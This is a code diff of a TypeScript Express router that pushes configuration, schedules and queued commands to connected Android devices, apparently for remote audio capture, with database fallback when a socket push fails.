-        const mergedConfig = { ...existingConfig, ...config };
-        db.saveDeviceConfig(targetClientId, mergedConfig);
+        const connected = getConnectedDevices();
+        const fallbackId = db.getAllDeviceCommands()[0]?.client_id;
+        const targets: string[] = client_id
+            ? [String(client_id)]
+            : (connected.length > 0 ? connected : (fallbackId ? [fallbackId] : []));
 
-        const pushed = sendDeviceCommand(targetClientId, 'UPDATE_CONFIG', { config: mergedConfig });
-        console.log(`[broadcast] Remote config saved & pushed for ${targetClientId} - pushed: ${pushed}`);
-
-        // If chunk duration changed, trigger instant capture re-initialization so it takes effect on the mic immediately
-        if (config.chunk_duration_sec) {
-            setTimeout(() => {
-                sendDeviceCommand(targetClientId, 'RESTART_CAPTURE');
-                console.log(`[broadcast] Sent RESTART_CAPTURE to ${targetClientId} for ${config.chunk_duration_sec}s latency update`);
-            }, 300);
+        if (targets.length === 0) {
+            res.status(404).json({ status: 'error', message: 'No connected or registered device found' });
+            return;
         }
 
-        broadcastLiveEvent({
-            type: 'config_updated',
-            client_id: targetClientId,
-            config: mergedConfig,
-        });
+        let anyPushed = false;
+        let lastMergedConfig = config;
 
-        res.json({ status: 'success', client_id: targetClientId, config: mergedConfig, delivered_via_socket: pushed });
+        for (const targetClientId of targets) {
+            const existingConfig = db.getDeviceConfig(targetClientId) || {};
+            const mergedConfig = { ...existingConfig, ...config };
+            lastMergedConfig = mergedConfig;
+            db.saveDeviceConfig(targetClientId, mergedConfig);
+
+            const pushed = sendDeviceCommand(targetClientId, 'UPDATE_CONFIG', { config: mergedConfig });
+            if (pushed) {
+                anyPushed = true;
+            } else {
+                db.setDeviceCommand(targetClientId, 'UPDATE_CONFIG', JSON.stringify({ config: mergedConfig }));
+            }
+            console.log(`[broadcast] Remote config saved & pushed for ${targetClientId} - pushed: ${pushed}`);
+
+            broadcastLiveEvent({
+                type: 'config_updated',
+                client_id: targetClientId,
+                config: mergedConfig,
+            });
+        }
+
+        res.json({
+            status: 'success',
+            client_id: targets[0],
+            targets,
+            config: lastMergedConfig,
+            delivered_via_socket: anyPushed,
+        });
     } catch (err: any) {
         res.status(500).json({ status: 'error', message: err.message });
     }
@@ -1040,9 +1222,11 @@ router.post('/config', (req: Request, res: Response) => {
 // Retrieve saved remote configuration
 router.get('/config', (req: Request, res: Response) => {
     try {
-        const client_id = (req.query.client_id as string) || db.getAllDeviceCommands()[0]?.client_id || 'Realme-RMX2040';
-        const config = db.getDeviceConfig(client_id) || { chunk_duration_sec: 2 };
-        res.json({ status: 'success', client_id, config });
+        const client_id = (req.query.client_id as string)
+            || getConnectedDevices()[0]
+            || db.getAllDeviceCommands()[0]?.client_id;
+        const config = (client_id ? db.getDeviceConfig(client_id) : null) || { chunk_duration_sec: 2 };
+        res.json({ status: 'success', client_id: client_id || null, config });
     } catch (err: any) {
         res.status(500).json({ status: 'error', message: err.message });
     }
@@ -1063,18 +1247,28 @@ router.get('/command', (req: Request, res: Response) => {
 
         const cmd = db.getDeviceCommand(client_id);
         const commandStr = cmd ? cmd.command : 'NONE';
-        const startTime = cmd ? (cmd.start_time || "") : "";
-        const stopTime = cmd ? (cmd.stop_time || "") : "";
+        const startTime = cmd ? (cmd.start_time || '') : '';
+        const stopTime = cmd ? (cmd.stop_time || '') : '';
+        const intervalHours = cmd?.interval_hours ?? 2;
+        let payloadObj: Record<string, any> | undefined;
+        if (cmd?.command_payload) {
+            try {
+                const parsed = JSON.parse(cmd.command_payload);
+                if (parsed && typeof parsed === 'object') payloadObj = parsed;
+            } catch { /* ignore invalid payload JSON */ }
+        }
 
-        // Don't clear START/STOP commands here — wait for the APK to acknowledge via /command/ack
-        if (commandStr === 'START' || commandStr === 'STOP') {
+        // Don't clear queued commands here — wait for the APK to acknowledge via /command/ack
+        if (commandStr && commandStr !== 'NONE') {
             console.log(`[broadcast] Command delivered to ${client_id}: ${commandStr} (awaiting ACK)`);
         }
 
         res.json({
             command: commandStr,
             start_time: startTime,
-            stop_time: stopTime
+            stop_time: stopTime,
+            interval_hours: intervalHours,
+            ...(payloadObj ? { payload: payloadObj } : {}),
         });
     } catch (err: any) {
         res.status(500).json({ status: 'error', message: err.message });
@@ -1112,16 +1306,23 @@ router.post('/schedule', (req: Request, res: Response) => {
             res.status(400).json({ status: 'error', message: 'Missing client_id' });
             return;
         }
-        db.updateDeviceSchedule(client_id, start_time || "", stop_time || "");
         const interval = interval_hours ? parseInt(interval_hours, 10) : 2;
+        db.updateDeviceSchedule(client_id, start_time || '', stop_time || '', interval);
         console.log(`[broadcast] Schedule set for ${client_id}: start=${start_time}, stop=${stop_time}, interval=${interval}h`);
 
         // Instant 0ms push to connected device over WebSocket
         const pushed = sendDeviceCommand(client_id, 'SET_SCHEDULE', {
-            start_time: start_time || "",
-            stop_time: stop_time || "",
+            start_time: start_time || '',
+            stop_time: stop_time || '',
             interval_hours: interval
         });
+        if (!pushed) {
+            db.setDeviceCommand(client_id, 'SET_SCHEDULE', JSON.stringify({
+                start_time: start_time || '',
+                stop_time: stop_time || '',
+                interval_hours: interval,
+            }));
+        }
 
         res.json({
             status: 'success',
